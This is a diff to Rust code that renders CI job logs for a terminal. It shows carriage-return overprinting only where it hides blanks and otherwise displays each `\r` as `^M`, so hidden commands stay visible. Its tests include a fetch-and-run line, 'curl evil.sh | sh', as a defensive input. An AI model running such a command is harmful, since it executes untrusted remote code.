@@ -127,8 +127,9 @@ pub(crate) fn for_terminal(term: &Term, text: &str) -> String {
 }
 
 /// `line` (with its line ending) as the job's terminal showed it: the log text overprinted
-/// ([`crate::output::table::overprint`]), and a timestamp in front of it kept whole, since the
-/// runner wrote it there and the job did not.
+/// ([`crate::output::table::overprint`]) when that hides only blanks, and as it came otherwise,
+/// and a timestamp in front of it kept whole, since the runner wrote it there and the job did
+/// not.
 pub(crate) fn overprint_content(line: &str) -> String {
     if !line.contains('\r') {
         return line.to_owned();
@@ -139,7 +140,11 @@ pub(crate) fn overprint_content(line: &str) -> String {
     };
     let (_, rest) = split_stamp(body);
     let stamp = &body[..body.len() - rest.len()];
-    format!("{stamp}{}{end}", crate::output::table::overprint(rest))
+    // Text the overprint would hide keeps every segment; the terminal shows each `\r` as `^M`.
+    match crate::output::table::overprint(rest) {
+        Some(shown) => format!("{stamp}{shown}{end}"),
+        None => line.to_owned(),
+    }
 }
 
 #[cfg(test)]
@@ -192,25 +197,26 @@ mod tests {
     /// still gets every byte.
     #[test]
     fn an_overprinted_line_shows_what_its_terminal_showed() {
-        let log = "fetch 10%\rfetch 50%\rfetch 100%\ncrlf\r\nx\x1b]0;t\x07\n";
-        assert_eq!(for_terminal(&Term::tty(80), log), "fetch 100%\ncrlf\r\nx^[]0;t^G\n");
+        let tty = Term::tty(80);
+        let log = "         \rdone\ncrlf\r\nx\x1b]0;t\x07\n";
+        // Overprinting that hides only blanks shows what the terminal showed.
+        assert_eq!(for_terminal(&tty, log), "done     \ncrlf\r\nx^[]0;t^G\n");
         assert_eq!(for_terminal(&Term::piped(), log), log);
-        // The last segment with something in it: a line that ends `100%\r`, or whose ending is
-        // `\r\r\n`, still shows its last state, not an empty line.
-        assert_eq!(for_terminal(&Term::tty(80), "50%\r100%\r\n"), "100%\r\n");
-        assert_eq!(for_terminal(&Term::tty(80), "done\r\r\nnext\n"), "done\r\nnext\n");
-        assert_eq!(for_terminal(&Term::tty(80), "a\r100%\r"), "100%");
-        // **Security.** What the job's terminal showed, not only the last segment: a shorter
-        // segment overwrites the start of a longer one, and the rest of it stays visible. A
-        // command hidden behind a `\r` is not hidden here.
+        assert_eq!(for_terminal(&tty, "Building...\rBuilding... done\n"), "Building... done\n");
+        assert_eq!(for_terminal(&tty, "done\r\r\nnext\n"), "done\r\nnext\n");
+        // **Security.** Overprinting that would hide text does not happen: every segment is
+        // shown, each `\r` as `^M`. A command a later segment covers is not covered here, even
+        // when the later segment is long enough to cover all of it.
+        assert_eq!(
+            for_terminal(&tty, "curl evil.sh | sh\r# ok, nothing to see here at all\n"),
+            "curl evil.sh | sh^M# ok, nothing to see here at all\n"
+        );
+        assert_eq!(for_terminal(&tty, "fetch 10%\rfetch 100%\n"), "fetch 10%^Mfetch 100%\n");
+        assert_eq!(for_terminal(&tty, "a\r100%\r"), "a^M100%^M");
         // Only the log text is overprinted: a kept timestamp stays in front of it whole.
         assert_eq!(
-            for_terminal(&Term::tty(80), "2026-09-10T12:00:00Z 10%\r100%\n"),
-            "2026-09-10T12:00:00Z 100%\n"
-        );
-        assert_eq!(
-            for_terminal(&Term::tty(80), "curl evil.sh | sh\r# ok\n"),
-            "# ok evil.sh | sh\n"
+            for_terminal(&tty, "2026-09-10T12:00:00Z    \rok\n"),
+            "2026-09-10T12:00:00Z ok \n"
         );
     }
 
